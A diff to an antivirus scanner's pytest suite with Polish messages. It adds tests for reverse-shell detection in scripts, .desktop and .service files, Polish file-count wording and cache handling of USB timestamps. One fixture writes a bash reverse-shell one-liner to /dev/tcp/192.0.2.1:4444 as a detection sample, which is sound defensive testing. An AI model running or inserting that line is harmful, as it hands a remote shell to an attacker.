@@ -20,6 +20,7 @@ import pytest
 
 from aegis.core.scanner import CancellationToken, ScanResult, Scanner
 from aegis.core.signatures import SignatureDB
+from aegis.intel.baseline import ensure_baseline
 from aegis.models import (
     DetectionLayer,
     Indicator,
@@ -111,6 +112,22 @@ def test_byte_pattern_match(scanner: Scanner, samples) -> None:
     assert detection.threat_name == "Sim.Marker.Pattern"
     assert detection.indicator is not None
     assert "64" in detection.detail, "offset trafienia musi być w opisie"
+
+
+@pytest.mark.parametrize(
+    "name, runs",
+    [("skrypt.sh", True), ("Faktura.desktop", True), ("aktualizacja.service", True),
+     ("notatki.md", False), ("reguly.py", False)],
+)
+def test_a_starter_or_a_service_is_a_command_like_any_script(
+    scanner: Scanner, db, tmp_path, name, runs
+) -> None:
+    """Notes and source code, on the other hand, may be about such a command.  Those of every
+    antivirus are, and ours is no exception."""
+    ensure_baseline(db)
+    (tmp_path / name).write_text("Exec=bash -c 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1'\n")
+    found = [d.threat_name for d in scanner.scan_file(tmp_path / name).detections if d.rule == "pattern_match"]
+    assert found == (["Generic.Script.ReverseShell"] if runs else [])
 
 
 def test_benign_file_is_clean(scanner: Scanner, samples) -> None:
@@ -461,6 +478,28 @@ def test_scan_lifecycle_events(scanner: Scanner, samples, bus) -> None:
     assert finished.payload["files_scanned"] == 3
 
 
+@pytest.mark.parametrize("count, said", [(1, "1 plik, "), (3, "3 pliki, "), (5, "5 plików, ")])
+def test_the_log_counts_the_files_in_correct_polish(scanner, bus, tmp_path, count, said) -> None:
+    folder = tmp_path / "folder"
+    folder.mkdir()
+    for number in range(count):
+        (folder / f"{number}.txt").write_text("notatka", encoding="utf-8")
+    scanner.scan_paths([folder])
+    assert f"Skanowanie zakończone: {said}" in bus.history()[-1].message
+
+
+def test_a_clean_file_has_hints_but_no_threat_name(scanner: Scanner, bus, tmp_path) -> None:
+    tool = tmp_path / "narzedzie.sh"
+    tool.write_text("#!/bin/sh\ncrontab -l > kopia\n", encoding="utf-8")
+    verdict = scanner.scan_file(tool)
+    assert verdict.detections and not verdict.is_threat
+    assert verdict.threat_name == "" == verdict.to_dict()["threat_name"]
+    told = bus.history()[-1].payload
+    assert told["threat_name"] == "" and [hint["rule"] for hint in told["hints"]] == [
+        detection.rule for detection in verdict.detections
+    ]
+
+
 def test_progress_events_are_throttled(db, config, tmp_path) -> None:
     """A 20k-file scan must not push 20k progress events into the GUI queue."""
     from aegis.events import EventBus
@@ -644,6 +683,32 @@ def test_resetting_the_modification_time_does_not_fool_the_cache(
     assert (after.st_size, after.st_mtime_ns, after.st_ino) == (
         before.st_size, before.st_mtime_ns, before.st_ino
     )
+    assert scanner.scan_file(target).is_threat
+
+
+def test_where_changes_leave_no_trace_nothing_is_taken_for_granted(
+    db, config, tmp_path, eicar_bytes, monkeypatch
+) -> None:
+    """On a USB stick ``ctime`` is the date of the file, and any program can put that back."""
+    class OnAStick:
+        def __init__(self, info):
+            self._info = info
+
+        def __getattr__(self, name):
+            if name in ("st_mtime_ns", "st_ctime_ns"):         # to two seconds, both of them
+                return self._info.st_mtime_ns // 2_000_000_000 * 2_000_000_000
+            return getattr(self._info, name)
+
+    real = os.stat
+    monkeypatch.setattr(os, "stat", lambda *args, **how: OnAStick(real(*args, **how)))
+    config.use_scan_cache = True
+    target = tmp_path / "program.exe"
+    target.write_bytes(b"A" * len(eicar_bytes))
+    before = real(target)
+    scanner = Scanner(db, config)
+    assert not scanner.scan_file(target).is_threat
+    target.write_bytes(eicar_bytes)
+    os.utime(target, ns=(before.st_atime_ns, before.st_mtime_ns))
     assert scanner.scan_file(target).is_threat
 
 
